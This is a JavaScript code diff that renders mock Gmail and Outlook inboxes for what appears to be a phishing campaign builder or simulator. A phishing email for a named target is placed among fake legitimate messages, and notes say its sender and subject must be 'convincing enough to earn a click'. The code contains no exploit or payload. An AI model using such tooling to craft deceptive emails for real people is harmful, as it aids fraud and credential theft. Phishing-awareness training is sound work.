+                <div class="ep-gmail-cattab">
+                    <div class="ep-gmail-cattab-top"><img class="ep-gmail-cattab-icon" src="${G}group_baseline_nv200_20dp.png" alt=""> Social <span class="ep-gmail-cattab-badge">${Math.floor(Math.random()*20+1)} new</span></div>
+                    <div class="ep-gmail-cattab-preview">LinkedIn &mdash; Ryan, see who viewed...</div>
+                </div>
+                <div class="ep-gmail-cattab">
+                    <div class="ep-gmail-cattab-top"><img class="ep-gmail-cattab-icon" src="${G}info_baseline_nv200_20dp.png" alt=""> Updates</div>
+                </div>
+            </div>
+
+            <!-- Email rows -->
+            ${rows}
+        </div>
+    </div>
+    <div class="ep-quirk-note" style="margin-top:10px;">
+        <strong>Inbox view:</strong> The phishing email (outlined in red) is shown as it would appear in the target's inbox among legitimate emails.
+        The subject line and sender name are the first things the target sees &mdash; they must be convincing enough to earn a click.
+        Click the highlighted row to see the opened email view.
+    </div>`;
+}
+
+// ── Shared Outlook Chrome Functions ────────────────────────────────────────────
+
+function renderOutlookSidebar(dark) {
+    return `
+        <div class="ep-outlook-sidebar">
+            <button class="ep-outlook-new-mail-btn">&#9993; New mail</button>
+            <div class="ep-outlook-nav-item active">
+                <span class="ep-outlook-nav-icon">&#128229;</span>Inbox
+                <span class="ep-outlook-nav-count">${randCount(5, 120)}</span>
+            </div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#9734;</span>Favorites
+            </div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#128221;</span>Drafts
+                <span class="ep-outlook-nav-count">${randCount(1, 15)}</span>
+            </div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#9993;</span>Sent Items
+            </div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#128465;</span>Deleted Items
+                <span class="ep-outlook-nav-count">${randCount(10, 300)}</span>
+            </div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#9888;</span>Junk Email
+                <span class="ep-outlook-nav-count">${randCount(20, 500)}</span>
+            </div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#128451;</span>Archive
+            </div>
+            <div class="ep-outlook-nav-divider"></div>
+            <div class="ep-outlook-nav-label">Folders</div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#128193;</span>Conversation History
+            </div>
+            <div class="ep-outlook-nav-item">
+                <span class="ep-outlook-nav-icon">&#128193;</span>RSS Subscriptions
+            </div>
+        </div>`;
+}
+
+function renderOutlookTopbar(dark) {
+    const targetInitial = ((epState.campaignCtx && epState.campaignCtx.targetName) || 'U').charAt(0).toUpperCase();
+    return `
+        <div class="ep-outlook-topbar">
+            <div class="ep-outlook-topbar-logo">
+                <div class="ep-outlook-topbar-logo-icon">O</div>
+                Outlook
+            </div>
+            <div class="ep-outlook-search">
+                &#128269; Search mail and people
+            </div>
+            <div class="ep-outlook-topbar-right">
+                <div class="ep-outlook-topbar-icon">&#9881;</div>
+                <div class="ep-outlook-topbar-icon">&#10067;</div>
+                <div class="ep-outlook-topbar-avatar">${targetInitial}</div>
+            </div>
+        </div>`;
+}
+
+function renderOutlookInbox(phishData, dark) {
+    const d = dark ? ' dark' : '';
+    let rows = '';
+    for (const e of (epState.builtInbox || [])) {
+        if (e.sender === '__PHISHING__') {
+            const pi = (phishData.fromName || 'S').charAt(0).toUpperCase();
+            rows += `<div class="ep-outlook-inbox-row unread phishing-target" onclick="setEmailView('reading')" title="Click to open this email">
+                <div class="ep-outlook-inbox-avatar" style="background:${phishData.avatarColor}">${pi}</div>
+                <div class="ep-outlook-inbox-content">
+                    <div class="ep-outlook-inbox-toprow">
+                        <div class="ep-outlook-inbox-sender-name">${escHtml(phishData.fromName)}</div>
+                        <div class="ep-outlook-inbox-time">${e.time}</div>
+                    </div>
+                    <div class="ep-outlook-inbox-subj">${escHtml(phishData.subject)}</div>
+                    <div class="ep-outlook-inbox-preview-text">${escHtml(phishData.previewText)}</div>
+                </div>
+            </div>`;
+        } else {
+            const readCls = e.read ? 'read' : 'unread';
+            const ei = (e.sender || 'S').charAt(0).toUpperCase();
+            const flagHtml = e.starred ? '<span class="ep-outlook-inbox-flag">&#9873;</span>' : '';
+            rows += `<div class="ep-outlook-inbox-row ${readCls}">
+                <div class="ep-outlook-inbox-avatar" style="background:${e.avatar}">${ei}</div>
+                <div class="ep-outlook-inbox-content">
+                    <div class="ep-outlook-inbox-toprow">
+                        <div class="ep-outlook-inbox-sender-name">${escHtml(e.sender)}</div>
+                        ${flagHtml}
+                        <div class="ep-outlook-inbox-time">${e.time}</div>
+                    </div>
+                    <div class="ep-outlook-inbox-subj">${escHtml(e.subject)}</div>
+                    <div class="ep-outlook-inbox-preview-text">${escHtml(e.preview)}</div>
+                </div>
+            </div>`;
+        }
+    }
+
+    return `
+    <div class="ep-outlook-inbox-wrap${d}">
+        ${renderOutlookSidebar(dark)}
+
+        <div class="ep-outlook-inbox-main">
+            ${renderOutlookTopbar(dark)}
+
+            <!-- Toolbar -->
+            <div class="ep-outlook-toolbar">
+                <div class="ep-outlook-toolbar-left">
+                    <button class="ep-outlook-toolbar-btn">&#9745;</button>
+                    <div class="ep-outlook-toolbar-sep"></div>
+                    <button class="ep-outlook-toolbar-btn">&#128451; Archive</button>
+                    <button class="ep-outlook-toolbar-btn">&#128465; Delete</button>
+                    <button class="ep-outlook-toolbar-btn">&#128193; Move to</button>
+                    <div class="ep-outlook-toolbar-sep"></div>
+                    <button class="ep-outlook-toolbar-btn">&#9873; Flag</button>
+                    <button class="ep-outlook-toolbar-btn">&#128233; Mark as</button>
+                    <button class="ep-outlook-toolbar-btn">&#8943; More</button>
+                </div>
+                <div class="ep-outlook-toolbar-right">
+                    Filter &#9662;
+                </div>
+            </div>
+
+            <!-- Focused / Other tabs -->
+            <div class="ep-outlook-focused-tabs">
+                <div class="ep-outlook-focused-tab active">Focused</div>
+                <div class="ep-outlook-focused-tab">Other</div>
+            </div>
+
+            <!-- Email rows -->
+            <div class="ep-outlook-inbox-list">
+                ${rows}
+            </div>
+        </div>
+    </div>
+    <div class="ep-quirk-note" style="margin-top:10px;">
+        <strong>Inbox view:</strong> The phishing email (outlined in red) appears among legitimate mail in Outlook's message list.
+        Outlook shows sender name, subject, and preview text in a stacked layout. Unread emails have a blue left bar.
+        Click the highlighted row to see the opened email view.
+    </div>`;
 }
 
 // Close on Escape key
